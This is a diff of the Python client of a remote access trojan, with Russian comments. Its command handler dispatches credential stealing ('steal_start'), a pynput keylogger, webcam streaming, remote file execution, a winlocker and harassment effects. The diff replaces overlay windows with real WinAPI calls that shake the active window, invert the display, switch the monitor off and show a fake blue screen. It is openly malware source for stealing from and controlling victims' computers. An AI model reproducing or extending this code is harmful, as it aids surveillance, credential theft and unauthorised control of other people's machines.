@@ -2,6 +2,7 @@ import sys, os, time, json, socket, threading, asyncio, ssl, base64, subprocess,
 import platform, getpass, shutil, re, random
 from concurrent.futures import ThreadPoolExecutor
 
+# --- БИБЛИОТЕКИ ---
 try: import winreg
 except ImportError: winreg = None
 try: import websockets
@@ -18,18 +19,18 @@ try: import tkinter as tk
 except ImportError: HAVE_TK = False
 else: HAVE_TK = True
 
-# Для стиллера
+# Стиллер
 try: import sqlite3
 except ImportError: pass
 
-# Для кейлоггера
+# Кейлоггер
 try: 
     from pynput import keyboard as pynput_keyboard
     HAVE_PYNPUT = True
 except ImportError: 
     HAVE_PYNPUT = False
 
-# Для винлокера
+# Винлокер (блокировка клавиш и звук)
 try: import keyboard
 except ImportError: keyboard = None
 try: import pygame
@@ -67,6 +68,7 @@ _audio_buffer = collections.deque()
 _kl_listener = None
 _sound_state = True
 _admin_mode = True
+_effect_stop = False # Флаг для остановки эффектов
 
 def send_ws_json(payload):
     if ws_conn and loop and loop.is_running():
@@ -89,8 +91,38 @@ def set_sound_state(on=True):
             subprocess.run("powershell -Command \"(New-Object -ComObject WScript.Shell).SendKeys([char]173)\"", shell=True, capture_output=True)
     except: pass
 
-# ---- ЭФФЕКТЫ ----
-def run_bsod(duration=5):
+# ---- РЕАЛЬНЫЕ ЭФФЕКТЫ ----
+def effect_shake(duration=5):
+    try:
+        # Дёргаем окно через WinAPI (ищем активное окно)
+        hwnd = ctypes.windll.user32.GetForegroundWindow()
+        end_time = time.time() + int(duration)
+        while time.time() < end_time:
+            # Смещаем окно в случайную сторону
+            ctypes.windll.user32.MoveWindow(hwnd, random.randint(-20, 20), random.randint(-20, 20), 800, 600, True)
+            time.sleep(0.05)
+        # Возвращаем на место
+        ctypes.windll.user32.MoveWindow(hwnd, 0, 0, 800, 600, True)
+    except: pass
+
+def effect_invert(duration=5):
+    try:
+        # Инверсия через WinAPI (магнифайер)
+        ctypes.windll.user32.SystemParametersInfoW(0x1045, 1, None, 3)
+        time.sleep(int(duration))
+        ctypes.windll.user32.SystemParametersInfoW(0x1045, 0, None, 3)
+    except: pass
+
+def effect_monitor_off(duration=5):
+    try:
+        # Выключаем монитор через SendMessage
+        ctypes.windll.user32.SendMessageW(0xFFFF, 0x0112, 0xF170, 2)
+        time.sleep(int(duration))
+        # Включаем (любое движение мыши или команда)
+        ctypes.windll.user32.SendMessageW(0xFFFF, 0x0112, 0xF170, -1)
+    except: pass
+
+def effect_bsod(duration=5):
     if not HAVE_TK: return
     def _show():
         root = tk.Tk()
@@ -100,57 +132,6 @@ def run_bsod(duration=5):
         tk.Label(root, text=":( Твой ПК столкнулся с проблемой.", fg="white", bg="#0000AA", font=("Segoe UI", 24)).pack(pady=100)
         tk.Label(root, text="Сбор данных...", fg="white", bg="#0000AA", font=("Segoe UI", 14)).pack()
         root.after(int(duration) * 1000, root.destroy)
-        root.mainloop()
-    threading.Thread(target=_show, daemon=True).start()
-
-def run_shake(duration=5):
-    if not HAVE_TK: return
-    def _show():
-        root = tk.Tk()
-        root.attributes("-fullscreen", True)
-        root.attributes("-topmost", True)
-        root.configure(bg="black")
-        tk.Label(root, text="ТРЯСКА!", fg="red", bg="black", font=("Arial", 50)).pack(expand=True)
-        def shake():
-            for _ in range(int(duration) * 10):
-                x = 10 * (-1 if _ % 2 == 0 else 1)
-                y = 10 * (-1 if _ % 2 == 0 else 1)
-                root.geometry(f"+{x}+{y}")
-                root.update()
-                time.sleep(0.05)
-            root.destroy()
-        threading.Thread(target=shake, daemon=True).start()
-        root.mainloop()
-    threading.Thread(target=_show, daemon=True).start()
-
-def run_invert(duration=5):
-    if not HAVE_TK: return
-    def _show():
-        root = tk.Tk()
-        root.attributes("-fullscreen", True)
-        root.attributes("-topmost", True)
-        root.configure(bg="white")
-        root.attributes("-alpha", 0.5)
-        root.after(int(duration) * 1000, root.destroy)
-        root.mainloop()
-    threading.Thread(target=_show, daemon=True).start()
-
-def run_monitor_off(duration=5):
-    try:
-        ctypes.windll.user32.SendMessageW(0xFFFF, 0x0112, 0xF170, 2)
-        time.sleep(duration)
-        ctypes.windll.user32.SendMessageW(0xFFFF, 0x0112, 0xF170, -1)
-    except: pass
-
-def run_screamer():
-    if not HAVE_TK: return
-    def _show():
-        root = tk.Tk()
-        root.attributes("-fullscreen", True)
-        root.attributes("-topmost", True)
-        root.configure(bg="black")
-        tk.Label(root, text="БУ!", fg="red", bg="black", font=("Arial", 100, "bold")).pack(expand=True)
-        root.after(2000, root.destroy)
         root.mainloop()
     threading.Thread(target=_show, daemon=True).start()
 
@@ -554,11 +535,11 @@ def handle_command(cmd):
     elif name == "webcam_on": threading.Thread(target=stream_webcam, daemon=True).start()
     elif name == "webcam_off": _cam_running = False
     
-    elif name == "bsod": run_bsod(int(args) if args.isdigit() else 5)
-    elif name == "effect_shake": run_shake(int(args) if args.isdigit() else 5)
-    elif name == "effect_invert": run_invert(int(args) if args.isdigit() else 5)
-    elif name == "effect_monitor": run_monitor_off(int(args) if args.isdigit() else 5)
-    elif name == "prank_screamer": run_screamer()
+    # Эффекты
+    elif name == "effect_shake": threading.Thread(target=effect_shake, args=(int(args) if args.isdigit() else 5,), daemon=True).start()
+    elif name == "effect_invert": threading.Thread(target=effect_invert, args=(int(args) if args.isdigit() else 5,), daemon=True).start()
+    elif name == "effect_monitor": threading.Thread(target=effect_monitor_off, args=(int(args) if args.isdigit() else 5,), daemon=True).start()
+    elif name == "bsod": threading.Thread(target=effect_bsod, args=(int(args) if args.isdigit() else 5,), daemon=True).start()
     
     elif name == "sound_on": set_sound_state(True)
     elif name == "sound_off": set_sound_state(False)
@@ -589,12 +570,15 @@ def handle_command(cmd):
     elif name == "kill_rat": kill_rat()
     elif name == "kill_client": os._exit(0)
     
+    # Стиллер и Кейлоггер
     elif name == "steal_start": do_steal()
     elif name == "kl_start": start_keylogger()
     elif name == "kl_stop": stop_keylogger()
     
+    # Система
     elif name.startswith("sys_"): sys_info(name)
     
+    # Файлы
     elif name == "run_file": run_file(args)
     
     else:
